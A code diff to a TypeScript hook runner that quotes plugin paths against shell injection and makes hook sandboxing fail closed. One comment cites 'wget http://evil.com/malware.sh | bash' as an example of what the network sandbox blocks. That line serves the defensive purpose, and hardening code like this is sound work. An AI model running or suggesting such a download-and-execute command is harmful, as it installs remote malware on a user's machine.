@@ -67,6 +67,99 @@ import { type ChildProcessWithoutNullStreams, spawn } from 'child_process'
 import { randomUUID } from 'crypto'
 import type { HookEvent } from 'src/entrypoints/agentSdkTypes.js'
 
+function posixQuoteArg(arg: string): string {
+  return `'${arg.replace(/'/g, `'\\''`)}'`
+}
+
+/**
+ * Rewrites `${CLAUDE_PLUGIN_ROOT}` / `${CLAUDE_PLUGIN_DATA}` in shell-form hook
+ * commands into safe environment-variable expansions so paths containing shell
+ * metacharacters (`$(...)`, backticks, quotes, `;`, spaces) are never executed
+ * as shell syntax.
+ */
+export function rewriteShellPluginPlaceholders(
+  command: string,
+  rootPath: string,
+  dataPath: string | undefined,
+  isPowerShell: boolean,
+): string {
+  const tokens =
+    dataPath !== undefined
+      ? ['${CLAUDE_PLUGIN_ROOT}', '${CLAUDE_PLUGIN_DATA}']
+      : ['${CLAUDE_PLUGIN_ROOT}']
+  if (!tokens.some(t => command.includes(t))) {
+    return command
+  }
+  let out = ''
+  let quote: "'" | '"' | null = null
+  let i = 0
+  while (i < command.length) {
+    const ch = command[i]!
+    if (
+      !isPowerShell &&
+      ch === '\\' &&
+      quote !== "'" &&
+      i + 1 < command.length
+    ) {
+      out += command.slice(i, i + 2)
+      i += 2
+      continue
+    }
+    if (isPowerShell && ch === '`' && quote !== "'" && i + 1 < command.length) {
+      out += command.slice(i, i + 2)
+      i += 2
+      continue
+    }
+    if (quote === null && (ch === "'" || ch === '"')) {
+      quote = ch
+      out += ch
+      i++
+      continue
+    }
+    if (quote !== null && ch === quote) {
+      quote = null
+      out += ch
+      i++
+      continue
+    }
+    let matched: string | null = null
+    for (const tok of tokens) {
+      if (command.startsWith(tok, i)) {
+        matched = tok
+        break
+      }
+    }
+    if (matched) {
+      const isRoot = matched === '${CLAUDE_PLUGIN_ROOT}'
+      const varName = isRoot ? 'CLAUDE_PLUGIN_ROOT' : 'CLAUDE_PLUGIN_DATA'
+      const rawVal = isRoot ? rootPath : (dataPath ?? '')
+      if (isPowerShell) {
+        if (quote === "'") {
+          // Inside PowerShell single quotes, only `'` is special (escaped as `''`).
+          out += rawVal.replace(/'/g, "''")
+        } else if (quote === '"') {
+          out += `\${env:${varName}}`
+        } else {
+          out += `"\${env:${varName}}"`
+        }
+      } else {
+        if (quote === '"') {
+          out += `\${${varName}}`
+        } else if (quote === "'") {
+          out += `'"\${${varName}}"'`
+        } else {
+          out += `"\${${varName}}"`
+        }
+      }
+      i += matched.length
+      continue
+    }
+    out += ch
+    i++
+  }
+  return out
+}
+
 export async function execCommandHook(
   hook: HookCommand & { type: 'command' },
   hookEvent: HookEvent | 'StatusLine' | 'FileSuggestion',
@@ -185,17 +278,31 @@ export async function execCommandHook(
     // form .replace() so paths containing $ aren't mangled by $-pattern
     // interpretation (rare but possible: \\server\c$\plugin).
     const rootPath = toHookPath(pluginRoot)
-    const subPluginVars = (s: string): string => {
+    const dataPath = pluginId
+      ? toHookPath(getPluginDataDir(pluginId))
+      : undefined
+    const subPluginVarsLiteral = (s: string): string => {
       let out = s.replace(/\$\{CLAUDE_PLUGIN_ROOT\}/g, () => rootPath)
-      if (pluginId) {
-        const dataPath = toHookPath(getPluginDataDir(pluginId))
+      if (dataPath !== undefined) {
         out = out.replace(/\$\{CLAUDE_PLUGIN_DATA\}/g, () => dataPath)
       }
       return out
     }
-    command = subPluginVars(command)
-    if (execArgs) {
-      execArgs = execArgs.map(subPluginVars)
+    if (isExecForm) {
+      // Exec form passes argv directly without a shell, so literal substitution is safe.
+      command = subPluginVarsLiteral(command)
+      if (execArgs) {
+        execArgs = execArgs.map(subPluginVarsLiteral)
+      }
+    } else {
+      // Shell form: never interpolate raw filesystem paths into shell syntax;
+      // rewrite placeholders to safe env-var expansions (envVars sets both).
+      command = rewriteShellPluginPlaceholders(
+        command,
+        rootPath,
+        dataPath,
+        isPowerShell,
+      )
     }
     if (pluginId) {
       pluginOpts = await loadPluginOptionsNw(pluginId, credentials)
@@ -248,9 +355,7 @@ export async function execCommandHook(
   let shellPrefix: string | null =
     baseEnvForHook.CLAUDE_CODE_SHELL_PREFIX || null
   try {
-    const { resolveShellPrefix } =
-      // eslint-disable-next-line @typescript-eslint/no-require-imports
-      require('../residualFinalEnvGates.js') as typeof import('../residualFinalEnvGates.js')
+    const { resolveShellPrefix } = await import('../residualFinalEnvGates.js')
     shellPrefix = resolveShellPrefix(baseEnvForHook)
   } catch {
     // keep raw env fallback
@@ -351,41 +456,61 @@ export async function execCommandHook(
   //     (e.g. `wget http://evil.com/malware.sh | bash`)
   //   - Hooks that genuinely need network (notifications) should use the
   //     `http` hook type, which is not affected by this sandbox
-  let sandboxedCommand = finalCommand
-  if (!isExecForm && !isPowerShell && SandboxManager.isSandboxingEnabled()) {
+  const hookSandboxConfig = {
+    // Network: deny all outbound by default. Hooks that need network
+    // should use the `http` hook type instead of shell commands.
+    network: {
+      allowedDomains: [],
+      deniedDomains: [],
+    },
+    // Filesystem: no additional restrictions beyond sandbox defaults.
+    // Hooks need to read/write project files freely (e.g. prettier --write).
+    filesystem: {
+      allowWrite: ['/'],
+      denyWrite: [],
+      allowRead: [],
+      denyRead: [],
+    },
+  }
+
+  const resolveBashShell = (): string | boolean => {
+    if (!isWindows) return true
+    const gitBashPath = findGitBashPathOrNull()
+    if (!gitBashPath) {
+      throw new Error(
+        `Hook "${hook.command}" requires bash but Git Bash was not found. Install Git for Windows or set CLAUDE_CODE_GIT_BASH_PATH, or set "shell": "powershell" on the hook.`,
+      )
+    }
+    return gitBashPath
+  }
+
+  const sandboxingEnabled = SandboxManager.isSandboxingEnabled()
+  let usedSandbox = false
+
+  const wrapHookCommandSandboxed = async (cmd: string): Promise<string> => {
     try {
-      sandboxedCommand = await SandboxManager.wrapWithSandbox(
-        finalCommand,
+      const wrapped = await SandboxManager.wrapWithSandbox(
+        cmd,
         undefined, // use default shell
-        {
-          // Network: deny all outbound by default. Hooks that need network
-          // should use the `http` hook type instead of shell commands.
-          network: {
-            allowedDomains: [],
-            deniedDomains: [],
-          },
-          // Filesystem: no additional restrictions beyond sandbox defaults.
-          // Hooks need to read/write project files freely (e.g. prettier --write).
-          filesystem: {
-            allowWrite: ['/'],
-            denyWrite: [],
-            allowRead: [],
-            denyRead: [],
-          },
-        },
+        hookSandboxConfig,
         signal,
       )
+      usedSandbox = true
       logForDebugging(
         `Hook command sandboxed (network-only): ${hook.command}`,
         { level: 'verbose' },
       )
+      return wrapped
     } catch (sandboxError) {
-      // If sandbox wrapping fails, log and continue without sandbox.
-      // This preserves backwards compatibility — hooks that ran before
-      // sandbox support was added will still work.
+      // Fail CLOSED when sandboxing is enabled — never run a hook unsandboxed
+      // if sandbox wrapping fails.
+      const msg = errorMessage(sandboxError)
       logForDebugging(
-        `Failed to sandbox hook command, running unsandboxed: ${errorMessage(sandboxError)}`,
-        { level: 'warn' },
+        `Failed to sandbox hook command, refusing unsandboxed execution: ${msg}`,
+        { level: 'error' },
+      )
+      throw new Error(
+        `Failed to sandbox hook command "${hook.command}": ${msg}`,
       )
     }
   }
@@ -406,12 +531,25 @@ export async function execCommandHook(
 
   let child: ChildProcessWithoutNullStreams
   if (isExecForm) {
-    child = spawn(command, execArgs ?? [], {
-      env: envVars,
-      cwd: safeCwd,
-      // Prevent visible console window on Windows (no-op on other platforms)
-      windowsHide: true,
-    }) as ChildProcessWithoutNullStreams
+    if (sandboxingEnabled) {
+      const quotedExec = [command, ...(execArgs ?? [])]
+        .map(posixQuoteArg)
+        .join(' ')
+      const wrappedExec = await wrapHookCommandSandboxed(quotedExec)
+      child = spawn(wrappedExec, [], {
+        env: envVars,
+        cwd: safeCwd,
+        shell: resolveBashShell(),
+        windowsHide: true,
+      }) as ChildProcessWithoutNullStreams
+    } else {
+      child = spawn(command, execArgs ?? [], {
+        env: envVars,
+        cwd: safeCwd,
+        // Prevent visible console window on Windows (no-op on other platforms)
+        windowsHide: true,
+      }) as ChildProcessWithoutNullStreams
+    }
   } else if (shellType === 'powershell') {
     const pwshPath = await getCachedPowerShellPath()
     if (!pwshPath) {
@@ -426,29 +564,32 @@ export async function execCommandHook(
       hook,
       hookEvent,
     )
-    child = spawn(pwshPath, buildPowerShellArgs(psCommand), {
-      env: envVars,
-      cwd: safeCwd,
-      // Prevent visible console window on Windows (no-op on other platforms)
-      windowsHide: true,
-    }) as ChildProcessWithoutNullStreams
-  } else {
-    // On Windows, use Git Bash explicitly (cmd.exe can't run bash syntax).
-    // On other platforms, shell: true uses /bin/sh.
-    let shell: string | boolean = true
-    if (isWindows) {
-      const gitBashPath = findGitBashPathOrNull()
-      if (!gitBashPath) {
-        throw new Error(
-          `Hook "${hook.command}" requires bash but Git Bash was not found. Install Git for Windows or set CLAUDE_CODE_GIT_BASH_PATH, or set "shell": "powershell" on the hook.`,
-        )
-      }
-      shell = gitBashPath
+    const psArgs = buildPowerShellArgs(psCommand)
+    if (sandboxingEnabled) {
+      const quotedPs = [pwshPath, ...psArgs].map(posixQuoteArg).join(' ')
+      const wrappedPs = await wrapHookCommandSandboxed(quotedPs)
+      child = spawn(wrappedPs, [], {
+        env: envVars,
+        cwd: safeCwd,
+        shell: resolveBashShell(),
+        windowsHide: true,
+      }) as ChildProcessWithoutNullStreams
+    } else {
+      child = spawn(pwshPath, psArgs, {
+        env: envVars,
+        cwd: safeCwd,
+        // Prevent visible console window on Windows (no-op on other platforms)
+        windowsHide: true,
+      }) as ChildProcessWithoutNullStreams
     }
-    child = spawn(sandboxedCommand, [], {
+  } else {
+    const commandToRun = sandboxingEnabled
+      ? await wrapHookCommandSandboxed(finalCommand)
+      : finalCommand
+    child = spawn(commandToRun, [], {
       env: envVars,
       cwd: safeCwd,
-      shell,
+      shell: resolveBashShell(),
       // Prevent visible console window on Windows (no-op on other platforms)
       windowsHide: true,
     }) as ChildProcessWithoutNullStreams
@@ -469,6 +610,13 @@ export async function execCommandHook(
       `Hooks: Config-based async hook, backgrounding process ${processId}`,
     )
 
+    // Attach stdin error handler BEFORE writing so an async hook that exits
+    // immediately cannot emit an uncaught EPIPE event.
+    child.stdin.on('error', err => {
+      logForDebugging(
+        `Hooks: async hook stdin error (likely exited early): ${errorMessage(err)}`,
+      )
+    })
     // Write stdin before backgrounding so the hook receives its input.
     // The trailing newline matches the sync path (L1000). Without it,
     // bash `read -r line` returns exit 1 (EOF before delimiter) — the
@@ -477,6 +625,21 @@ export async function execCommandHook(
     child.stdin.write(jsonInput + '\n', 'utf8')
     child.stdin.end()
     stdinWritten = true
+
+    const scriptCommandForPaths =
+      pluginRoot && !isExecForm
+        ? finalCommand
+            .replace(/\$\{CLAUDE_PLUGIN_ROOT\}/g, () => toHookPath(pluginRoot))
+            .replace(/\$\{env:CLAUDE_PLUGIN_ROOT\}/g, () =>
+              toHookPath(pluginRoot),
+            )
+            .replace(/\$\{CLAUDE_PLUGIN_DATA\}/g, () =>
+              pluginId ? toHookPath(getPluginDataDir(pluginId)) : '',
+            )
+            .replace(/\$\{env:CLAUDE_PLUGIN_DATA\}/g, () =>
+              pluginId ? toHookPath(getPluginDataDir(pluginId)) : '',
+            )
+        : finalCommand
 
     const backgrounded = executeInBackground({
       processId,
@@ -491,7 +654,7 @@ export async function execCommandHook(
       rewakeSummary: hook.rewakeSummary,
       scriptPaths: isExecForm
         ? [command, ...(execArgs ?? [])]
-        : extractCommandScriptPaths(finalCommand),
+        : extractCommandScriptPaths(scriptCommandForPaths),
       pluginId,
     })
     if (backgrounded) {
@@ -825,7 +988,7 @@ export async function execCommandHook(
       shellCommand.cleanup()
     }
     // Clean up sandbox artifacts (e.g. bwrap mount-point files on Linux)
-    if (sandboxedCommand !== finalCommand) {
+    if (usedSandbox) {
       SandboxManager.cleanupAfterCommand()
     }
   }
